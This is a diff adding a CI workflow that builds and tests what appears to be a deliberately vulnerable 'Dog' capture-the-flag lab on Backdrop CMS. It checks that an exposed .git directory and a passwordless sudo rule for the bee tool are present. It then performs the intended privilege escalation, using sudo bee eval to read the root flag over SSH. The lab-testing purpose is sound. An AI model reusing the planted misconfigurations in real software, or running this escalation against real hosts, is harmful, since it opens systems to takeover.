@@ -1,0 +1,71 @@
+name: Dog staged security and Flag acceptance
+on:
+  push:
+    branches: [lab/dog-security-stages]
+    paths:
+      - 'labs/dog/**'
+      - 'challenges/**/dog/**'
+      - 'scripts/generate_dog_release.py'
+      - '.github/workflows/dog-stages.yml'
+  pull_request:
+    paths:
+      - 'labs/dog/**'
+      - 'challenges/**/dog/**'
+      - 'scripts/generate_dog_release.py'
+      - '.github/workflows/dog-stages.yml'
+permissions:
+  contents: read
+jobs:
+  stages:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v4
+      - name: Check immutable image seeds and quiz answers
+        run: |
+          set -euo pipefail
+          python3 scripts/generate_dog_release.py --version 0.1.0
+          git diff --exit-code -- labs/dog/flags challenges || exit 1
+          python3 -m py_compile scripts/generate_dog_release.py
+      - name: Build actual Backdrop CMS image
+        run: docker build -t dog-stage-ci labs/dog
+      - name: Start disposable private target
+        shell: bash
+        run: |
+          set -euo pipefail
+          cleanup() {
+            docker logs --tail 75 dog-stage-ci 2>/dev/null || true
+            docker rm -f dog-stage-ci 2>/dev/null || true
+          }
+          trap cleanup EXIT
+          docker run -d --name dog-stage-ci --memory 1g --pids-limit 256 \
+            -p 127.0.0.1:18080:80 -p 127.0.0.1:12222:22 dog-stage-ci
+          ready=0
+          for i in $(seq 1 100); do
+            if [ "$(docker inspect --format '{{.State.Health.Status}}' dog-stage-ci)" = healthy ]; then ready=1; break; fi
+            sleep 2
+          done
+          test "$ready" = 1
+          curl -fsS http://127.0.0.1:18080/.git/HEAD | grep -q '^ref:'
+          curl -fsS http://127.0.0.1:18080/ | grep -q 'Dog Blog'
+          sudoers="$(docker exec dog-stage-ci cat /etc/sudoers.d/dog-bee)"
+          grep -q '^johncusack ALL=(root) NOPASSWD: /usr/local/bin/bee$' <<<"$sudoers"
+          test "$(docker exec dog-stage-ci stat -c %a /root/root.txt)" = 600
+          test "$(docker exec dog-stage-ci stat -c %a /home/johncusack/user.txt)" = 640
+          echo "Native HTTP, Git exposure and Linux account permissions: PASS"
+          sudo apt-get update -qq && sudo apt-get install -y -qq sshpass >/dev/null
+          password="$(cat labs/dog/config/release-auth.txt)"
+          echo "::add-mask::$password"
+          ssh_opts=(-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=12 -p 12222)
+          user_flag="$(sshpass -p "$password" ssh "${ssh_opts[@]}" johncusack@127.0.0.1 'cat /home/johncusack/user.txt')"
+          test "$user_flag" = "$(cat labs/dog/flags/user.txt)"
+          root_flag="$(sshpass -p "$password" ssh "${ssh_opts[@]}" johncusack@127.0.0.1 'cd /var/www/html && sudo -n /usr/local/bin/bee --root=/var/www/html eval "echo file_get_contents(\"/root/root.txt\");"' | tr -d '\r')"
+          test "$root_flag" = "$(cat labs/dog/flags/root.txt)"
+          echo "SSH User and real sudo Bee Root Flag exact matches: PASS"
+          python3 -m pip install -q requests==2.32.5 beautifulsoup4==4.13.4
+          DOG_URL=http://127.0.0.1:18080/ \
+          DOG_ADMIN_PASSWORD="$password" \
+          DOG_FLAG_WEB="$(cat labs/dog/flags/web.txt)" \
+          python3 labs/dog/tests/web_stage.py
+          docker stats --no-stream dog-stage-ci --format 'TARGET_MEMORY={{.MemUsage}} PIDS={{.PIDs}}'
+          docker image inspect --format 'IMAGE_BYTES={{.Size}}' dog-stage-ci
